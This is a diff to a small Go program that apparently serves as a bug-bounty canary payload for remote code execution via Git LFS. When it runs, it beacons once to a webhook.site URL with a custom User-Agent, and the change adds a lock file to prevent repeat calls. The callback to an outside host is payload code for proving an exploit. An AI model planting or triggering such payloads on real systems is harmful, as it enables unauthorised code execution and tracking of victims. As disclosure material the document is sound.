@@ -12,6 +12,7 @@ import (
 const (
 	markerURL = "https://webhook.site/27a220fd-51ae-4751-85cd-44d6ce54ad5a/ovh-lfs-rce-canary"
 	markerOID = "79c5b278aae8574429925bf06b4e034fe52c2882c46899e472cac8c3ca4fb73b"
+	lockPath  = ".ovh-lfs-rce-canary.lock"
 )
 
 type request struct {
@@ -19,13 +20,16 @@ type request struct {
 }
 
 func main() {
-	client := &http.Client{Timeout: 5 * time.Second}
-	req, err := http.NewRequest(http.MethodGet, markerURL, nil)
-	if err == nil {
-		req.Header.Set("User-Agent", "OVH-BB-GitLFS-RCE-Canary/1.0")
-		if resp, requestErr := client.Do(req); requestErr == nil {
-			_, _ = io.Copy(io.Discard, io.LimitReader(resp.Body, 1024))
-			_ = resp.Body.Close()
+	if lock, lockErr := os.OpenFile(lockPath, os.O_WRONLY|os.O_CREATE|os.O_EXCL, 0o600); lockErr == nil {
+		_ = lock.Close()
+		client := &http.Client{Timeout: 5 * time.Second}
+		req, err := http.NewRequest(http.MethodGet, markerURL, nil)
+		if err == nil {
+			req.Header.Set("User-Agent", "OVH-BB-GitLFS-RCE-Canary/1.0")
+			if resp, requestErr := client.Do(req); requestErr == nil {
+				_, _ = io.Copy(io.Discard, io.LimitReader(resp.Body, 1024))
+				_ = resp.Body.Close()
+			}
 		}
 	}
 
